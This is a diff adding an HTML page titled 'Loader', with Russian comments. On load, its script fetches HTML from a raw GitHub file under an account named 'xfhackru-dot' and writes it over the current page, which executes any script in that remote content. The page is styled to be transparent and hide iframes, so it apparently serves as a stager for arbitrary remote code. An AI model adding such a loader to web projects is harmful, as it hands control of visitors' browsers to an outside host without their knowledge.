@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Загрузчик</title>
+    <style>
+        body { margin: 0; background: transparent; overflow: hidden; }
+        iframe { display: none; }
+    </style>
+</head>
+<body>
+    <script>
+        (async () => {
+            const url = 'https://raw.githubusercontent.com/xfhackru-dot/downloader/main/downloader.html';
+            
+            try {
+                const response = await fetch(url);
+                const html = await response.text();
+                
+                // Вариант 1: Заменить текущую страницу
+                document.open();
+                document.write(html);
+                document.close();
+                
+                // Вариант 2: Открыть в новом окне (если нужно)
+                // const win = window.open('', '_blank');
+                // win.document.write(html);
+                // win.document.close();
+            } catch (error) {
+                console.error('Ошибка загрузки:', error);
+                // Можно редиректнуть на fallback страницу
+                // window.location.href = 'fallback.html';
+            }
+        })();
+    </script>
+</body>
+</html>
